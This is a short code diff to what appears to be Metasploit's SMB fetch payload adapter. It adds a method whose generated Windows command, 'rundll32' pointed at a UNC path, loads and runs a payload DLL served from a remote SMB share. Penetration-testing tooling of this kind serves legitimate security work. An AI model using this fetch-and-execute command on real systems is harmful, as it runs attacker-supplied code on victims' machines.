@@ -18,6 +18,14 @@ module Msf::Payload::Adapter::Fetch::SMB
     'SMB'
   end
 
+  # Loads the served payload DLL using the existing SMB fetch entry point.
+  #
+  # @param _opts [Hash] Fetch command generation options.
+  # @return [String] The Windows command that executes the served file.
+  def generate_fetch_commands(**_opts)
+    "rundll32 #{unc},0"
+  end
+
   def cleanup_handler
     if @fetch_service
       cleanup_smb_fetch_service(@fetch_service)
